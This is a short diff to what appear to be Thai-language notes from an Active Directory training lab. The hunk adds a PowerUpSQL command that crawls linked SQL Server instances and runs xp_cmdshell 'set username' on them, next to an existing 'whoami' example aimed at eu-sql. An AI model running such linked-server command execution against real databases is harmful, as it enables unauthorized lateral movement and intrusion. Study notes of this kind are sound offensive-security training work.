@@ -103,6 +103,10 @@ Get-SQLServerLinkCrawl -Instance dcorp-mssql -Verbose
 Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "exec master..xp_cmdshell 'whoami'" -QueryTarget eu-sql
 ```
 
+```powershell
+Get-SQLServerLinkCrawl -Instance dcorp-mssql.dollarcorp.moneycorp.local  -Query "exec master..xp_cmdshell 'set username'"
+```
+
 → รันคำสั่งบน eu-sql โดยตรงเลยครับ!
 
 ---
